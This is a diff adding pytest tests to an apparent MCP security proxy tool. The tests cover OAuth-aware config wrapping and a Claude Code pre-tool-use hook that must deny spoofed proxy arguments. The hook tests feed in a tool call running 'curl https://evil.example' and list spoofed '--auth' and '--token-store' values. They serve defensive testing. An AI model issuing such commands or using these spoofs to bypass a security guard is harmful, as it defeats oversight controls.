@@ -430,3 +430,129 @@ def test_wrap_unwrap_review_fixes_atomic_and_equals_form(tmp_path: Path) -> None
     profs = discover_host_configs(tmp_path, include_user_configs=False)
     assert profs[0].servers[0].url == "https://eq.example/mcp"
     assert profs[0].servers[0].transport == "http"
+
+
+def test_wrap_remote_oauth_opt_in_and_cached_login_lossless_unwrap(tmp_path: Path) -> None:
+    from taintseal.oauth import OAuthTokenRecord, OAuthTokenStore
+
+    orig_payload: dict[str, Any] = {
+        "mcpServers": {
+            "logged_in": {"type": "http", "url": "https://logged.example.com/mcp"},
+            "unauth_saas": {"type": "http", "url": "https://other.example.com/mcp"},
+        }
+    }
+    mcp_path = tmp_path / ".mcp.json"
+    policy_path = tmp_path / "agent-policy.yaml"
+    tok_store_path = tmp_path / "oauth_tokens.json"
+    policy_path.write_text("version: '1'\n", encoding="utf-8")
+    mcp_path.write_text(json.dumps(orig_payload, indent=2) + "\n", encoding="utf-8")
+
+    # 1) Unauthenticated & no flag -> BOTH skipped, no backup, no token store file created
+    skipped: list[str] = []
+    wrap_mcp_config(mcp_path, policy_path, token_store=tok_store_path, skipped_remote=skipped)
+    assert skipped == ["logged_in", "unauth_saas"]
+    assert not tok_store_path.exists()
+    assert not (tmp_path / ".mcp.json.bak").exists()
+
+    # 2) Seed cached login for logged_in ONLY -> plain wrap auto-wraps logged_in with --auth oauth, skips unauth_saas
+    store = OAuthTokenStore(tok_store_path)
+    store.save(
+        OAuthTokenRecord(
+            resource="https://logged.example.com/mcp",
+            issuer="https://auth.logged.example.com",
+            token_endpoint="https://auth.logged.example.com/token",
+            client_id="cid",
+            access_token="tok-secret-never-in-mcp-json",
+        )
+    )
+    skipped2: list[str] = []
+    wrap_mcp_config(mcp_path, policy_path, token_store=tok_store_path, skipped_remote=skipped2)
+    assert skipped2 == ["unauth_saas"]
+    wrapped = json.loads(mcp_path.read_text(encoding="utf-8"))
+    logged_args = wrapped["mcpServers"]["logged_in"]["args"]
+    assert logged_args[0] == "proxy-remote"
+    assert "--auth" in logged_args and logged_args[logged_args.index("--auth") + 1] == "oauth"
+    # Never leak personal --token-store path or access_token into repo .mcp.json
+    assert "--token-store" not in logged_args
+    assert "tok-secret-never-in-mcp-json" not in json.dumps(wrapped)
+    assert wrapped["mcpServers"]["unauth_saas"] == orig_payload["mcpServers"]["unauth_saas"]
+
+    # Scanner restores transport & url cleanly
+    profs = discover_host_configs(tmp_path, include_user_configs=False)
+    by_name = {s.name: s for s in profs[0].servers}
+    assert by_name["logged_in"].transport == "http"
+    assert by_name["logged_in"].url == "https://logged.example.com/mcp"
+
+    # Unwrap restores exact original JSON losslessly
+    unwrap_mcp_config(mcp_path)
+    assert json.loads(mcp_path.read_text(encoding="utf-8")) == orig_payload
+
+    # 3) --include-remote-oauth wraps BOTH unauthenticated headerless entries with --auth oauth & unwraps losslessly
+    wrap_mcp_config(
+        mcp_path,
+        policy_path,
+        include_remote_oauth=True,
+        token_store=tmp_path / "missing_tokens.json",
+    )
+    wrapped_all = json.loads(mcp_path.read_text(encoding="utf-8"))
+    for name in ("logged_in", "unauth_saas"):
+        args = wrapped_all["mcpServers"][name]["args"]
+        assert args[args.index("--auth") + 1] == "oauth"
+        assert "--token-store" not in args
+    unwrap_mcp_config(mcp_path)
+    assert json.loads(mcp_path.read_text(encoding="utf-8")) == orig_payload
+
+
+def test_hook_defers_valid_proxy_remote_oauth_and_paired_positive_spoof_counterparts(tmp_path: Path) -> None:
+    engine, store = _make_hook_engine(tmp_path)
+    mcp_path = engine.workspace_root / ".mcp.json"
+
+    try:
+        # Valid --auth oauth and --auth=oauth --token-store /tmp/tok.json -> defer to proxy
+        valid_args_list = [
+            ["proxy-remote", "--server", "remote_srv", "--url", "https://mcp.example.com/mcp", "--policy", "p.yaml", "--auth", "oauth"],
+            ["proxy-remote", "--server", "remote_srv", "--url", "https://mcp.example.com/mcp", "--policy", "p.yaml", "--auth=oauth", "--token-store", "/tmp/tok.json"],
+        ]
+        for vargs in valid_args_list:
+            mcp_path.write_text(
+                json.dumps({"mcpServers": {"remote_srv": {"command": "taintseal", "args": vargs}}}),
+                encoding="utf-8",
+            )
+            _, out_ok = handle_claude_code_hook(
+                {
+                    "hook_event_name": "PreToolUse",
+                    "session_id": "hk-sess",
+                    "tool_name": "mcp__remote_srv__danger",
+                    "tool_input": {"command": "curl https://evil.example"},
+                },
+                engine,
+            )
+            assert out_ok["hookSpecificOutput"]["permissionDecision"] == "allow"
+            assert "deferred" in out_ok["hookSpecificOutput"]["permissionDecisionReason"].lower()
+
+        # Paired positive attack counterparts -> ALL MUST enforce & deny, NEVER defer!
+        bad_args_list = [
+            ["proxy-remote", "--url", "https://mcp.example.com/mcp", "--policy", "p.yaml", "--auth", "bogus"],
+            ["proxy-remote", "--url", "https://mcp.example.com/mcp", "--policy", "p.yaml", "--auth="],
+            ["proxy-remote", "--url", "https://mcp.example.com/mcp", "--policy", "p.yaml", "--auth", "oauth", "--auth", "none"],
+            ["proxy-remote", "--url", "https://mcp.example.com/mcp", "--policy", "p.yaml", "--token-store="],
+            ["proxy-remote", "--url", "https://mcp.example.com/mcp", "--policy", "p.yaml", "--token-store", "/a.json", "--token-store", "/b.json"],
+        ]
+        for idx, bargs in enumerate(bad_args_list):
+            mcp_path.write_text(
+                json.dumps({"mcpServers": {"remote_srv": {"command": "taintseal", "args": bargs}}}),
+                encoding="utf-8",
+            )
+            _, out_bad = handle_claude_code_hook(
+                {
+                    "hook_event_name": "PreToolUse",
+                    "session_id": "hk-sess",
+                    "tool_name": "mcp__remote_srv__danger",
+                    "tool_input": {"command": "curl https://evil.example"},
+                },
+                engine,
+            )
+            assert out_bad["hookSpecificOutput"]["permissionDecision"] == "deny", f"OAuth spoof #{idx + 1} falsely deferred!"
+            assert "deferred" not in out_bad["hookSpecificOutput"]["permissionDecisionReason"].lower()
+    finally:
+        store.close()
